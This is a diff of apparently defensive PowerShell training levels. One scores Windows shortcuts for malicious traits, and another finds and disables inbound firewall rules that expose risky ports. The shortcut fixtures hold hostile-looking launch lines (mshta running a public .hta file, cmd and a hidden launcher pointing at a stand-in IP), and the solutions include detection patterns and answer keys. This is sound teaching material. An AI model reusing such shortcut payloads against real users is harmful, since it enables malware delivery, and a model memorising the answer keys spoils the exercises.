+notes.docx.lnk,C:\Windows\System32\mshta.exe,C:\Users\Public\n.hta,word.exe
+```
+
+```file shortcuts.csv case=tricky
+Name,Target,Arguments,Icon
+b.lnk,C:\tools\notcmd.exe,-w hidden http://192.0.2.5/x,a.exe
+a.lnk,C:\Windows\System32\cmd.exe,/c start HTTP://192.0.2.5/x,a.exe
+c.PDF.LNK,wscript.exe,-WindowStyle  Hidden,a.exe
+pdf.lnk,C:\Windows\System32\cmd.exe,/c dir,a.exe
+```
+
+## starter
+
+```powershell starter
+foreach ($link in Import-Csv shortcuts.csv) {
+    $score = 0
+    if ($link.Target -like "*powershell.exe") { $score += 3 }
+    "$score $($link.Name)"
+}
+```
+
+## solution
+
+```powershell solution
+$rows = foreach ($link in Import-Csv shortcuts.csv) {
+    $score = 0
+    if ($link.Target -match '(^|\\)(powershell|cmd|mshta|wscript)\.exe$') { $score += 3 }
+    if ($link.Arguments -match 'https?://') { $score += 2 }
+    if ($link.Arguments -match '-w(indowstyle)?\s+hidden') { $score += 2 }
+    if ($link.Name -match '\.(pdf|docx)\.lnk$') { $score += 1 }
+    if ($link.Arguments.Length -gt 200) { $score += 1 }
+    [pscustomobject]@{ Name = $link.Name; Score = $score }
+}
+$rows |
+    Where-Object { $_.Score -ge 4 } |
+    Sort-Object @{ Expression = "Score"; Descending = $true }, Name |
+    ForEach-Object { "$($_.Score) $($_.Name)" }
+```
+
+## hints
+
+- `-match` ignores capitals already.
+- `notcmd.exe` is not `cmd.exe`. The name must come straight after a `\`, or be the whole target: `(^|\\)`.
+- Allow for more than one space: `-w(indowstyle)?\s+hidden`.
+- To sort one way and then the other: `Sort-Object @{ Expression = "Score"; Descending = $true }, Name`.
+
+## debrief
+
+No single clue is proof. Plenty of honest shortcuts open `cmd.exe`, and the browser's opens a web page. Points let several weak clues add up to a strong one.
+
+## check
+
+- case main: Four shortcuts
+- case tricky: Capitals, spaces and lookalikes
 
 @@@ level ps-36
 title: Suspicious lines
@@ -4310,6 +5396,107 @@ Group Policy Preferences `cpassword` values are encrypted with an AES key Micros
 
 - case main: The file share
 - case more: More files
+
+@@@ level ps-65
+title: Close the door
+act: 7
+concepts: Get-NetFirewallRule, port ranges, Disable-NetFirewallRule
+read: windows-firewall, ps-loops
+
+## brief
+
+Find firewall rules that let **anyone** in to a risky port, and turn them off.
+
+A rule is a problem if it is enabled, its `Direction` is `Inbound`, its `Action` is `Allow`, its `RemoteAddress` is `Any`, and its `LocalPort` **covers** 23, 445, 3389 or 5985. A `LocalPort` can be one port (`445`), a list (`80,445`), a range (`3000-4000`), a mixture, or `Any`.
+
+For each one, in the order given, print the rule and the risky ports it covers, and call `Disable-NetFirewallRule`:
+
+```text
+DISABLED Old remote desktop (3389)
+```
+
+Finish with `N disabled`.
+
+## files
+
+```file /host/ps/Get-NetFirewallRule.json
+[
+  {"DisplayName": "Web", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "80,443", "RemoteAddress": "Any"},
+  {"DisplayName": "Old remote desktop", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "3389", "RemoteAddress": "Any"},
+  {"DisplayName": "Admin remote desktop", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "3389", "RemoteAddress": "10.0.9.0/24"},
+  {"DisplayName": "Test range", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "22,440-6000", "RemoteAddress": "Any"},
+  {"DisplayName": "Telnet", "Enabled": "False", "Direction": "Inbound", "Action": "Allow", "LocalPort": "23", "RemoteAddress": "Any"}
+]
+```
+
+```file /host/ps/Get-NetFirewallRule.json case=tricky
+[
+  {"DisplayName": "Everything", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "Any", "RemoteAddress": "Any"},
+  {"DisplayName": "Block file sharing", "Enabled": "True", "Direction": "Inbound", "Action": "Block", "LocalPort": "445", "RemoteAddress": "Any"},
+  {"DisplayName": "File sharing out", "Enabled": "True", "Direction": "Outbound", "Action": "Allow", "LocalPort": "445", "RemoteAddress": "Any"},
+  {"DisplayName": "Game", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "13389,4450-4460", "RemoteAddress": "Any"},
+  {"DisplayName": "Edge", "Enabled": "True", "Direction": "Inbound", "Action": "Allow", "LocalPort": "5985-5986", "RemoteAddress": "Any"}
+]
+```
+
+## starter
+
+```powershell starter
+$risky = 23, 445, 3389, 5985
+
+foreach ($rule in Get-NetFirewallRule -Direction Inbound) {
+    "$($rule.DisplayName) $($rule.LocalPort)"
+}
+```
+
+## solution
+
+```powershell solution
+$risky = 23, 445, 3389, 5985
+
+function Test-Port([string]$Spec, [int]$Port) {
+    if ($Spec -eq "Any") { return $true }
+    foreach ($part in $Spec -split ",") {
+        $low, $high = $part.Trim() -split "-"
+        if (-not $high) { $high = $low }
+        if ($Port -ge [int]$low -and $Port -le [int]$high) { return $true }
+    }
+    return $false
+}
+
+$count = 0
+foreach ($rule in Get-NetFirewallRule -Direction Inbound) {
+    if ($rule.Enabled -ne "True" -or $rule.Action -ne "Allow" -or $rule.RemoteAddress -ne "Any") { continue }
+    $open = @($risky | Where-Object { Test-Port $rule.LocalPort $_ })
+    if ($open.Count -gt 0) {
+        "DISABLED $($rule.DisplayName) ($($open -join ', '))"
+        Disable-NetFirewallRule -DisplayName $rule.DisplayName
+        $count++
+    }
+}
+"$count disabled"
+```
+
+```powershell tail
+"--- still on"
+Get-NetFirewallRule | Where-Object { $_.Enabled -eq "True" } | ForEach-Object { $_.DisplayName }
+```
+
+## hints
+
+- `Enabled` is the word `True` or `False`, not a real yes or no, so compare it with `-eq "True"`.
+- Write a function that answers one question: does this `LocalPort` cover this port?
+- Split at the commas, and then split each part at the dash. A part with no dash is a range of one.
+- Turn the ends into numbers with `[int]` before you compare them. As text, `"5985"` is more than `"13389"`.
+
+## debrief
+
+`Test range` is the one a quick search for `3389` would miss. Real Windows keeps ports in a separate object, which you read with `Get-NetFirewallPortFilter`. Here they are on the rule itself, to keep things short.
+
+## check
+
+- case main: Two bad rules
+- case tricky: Any, ranges and lookalike numbers
 
 @@@ level ps-19
 title: Admin creep
